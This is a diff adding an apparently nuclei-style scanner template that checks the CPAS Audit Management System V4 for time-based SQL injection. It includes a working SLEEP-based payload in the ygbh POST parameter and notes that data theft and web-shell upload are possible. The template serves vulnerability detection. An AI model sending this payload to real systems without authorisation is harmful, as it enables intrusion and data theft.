@@ -1,0 +1,49 @@
+id: cpas-managment-sqli
+name: CPAS Management System - SQL Injection
+author: s4e-io
+severity: high
+description: The CPAS Audit Management System V4 has been identified with an SQL injection vulnerability in the getCurserIfAllowLogin endpoint. This flaw allows unauthenticated remote attackers to exploit the system by injecting malicious SQL queries. Through this vulnerability, attackers can retrieve sensitive data from the database and, under high-privilege circumstances, upload malicious payloads such as web shells to the server. This could potentially lead to a full compromise of the server's system. The vulnerability is triggered via a crafted HTTP POST request containing a malicious ygbh parameter, making it a critical issue that requires immediate remediation to protect the integrity of the system.
+tags:
+- cpas
+- cms
+- sqli
+- time-based-sqli
+- vuln
+- nuclei
+references:
+- https://github.com/wy876/POC/blob/main/%E5%8C%97%E4%BA%AC%E5%8F%8B%E6%95%B0%E8%81%9A%E7%A7%91%E6%8A%80/CPAS%E5%AE%A1%E8%AE%A1%E7%AE%A1%E7%90%86%E7%B3%BB%E7%BB%9FgetCurserIfAllowLogin%E5%AD%98%E5%9C%A8SQL%E6%B3%A8%E5%85%A5%E6%BC%8F%E6%B4%9E.md
+info:
+  cwe-id: CWE-89
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET /cpasm4/login HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- raw:
+  - 'POST /cpasm4/cpasList/getCurserIfAllowLogin HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+
+    ygbh=q'' AND (SELECT 1635 FROM (SELECT(SLEEP(7)))mlQT) AND ''qoYJ''=''qoYJ'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - duration>=7
+    - contains(content_type, "text/plain")
+    - status_code == 200
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_1, "/cpasm4/mobileQRCodeController/")
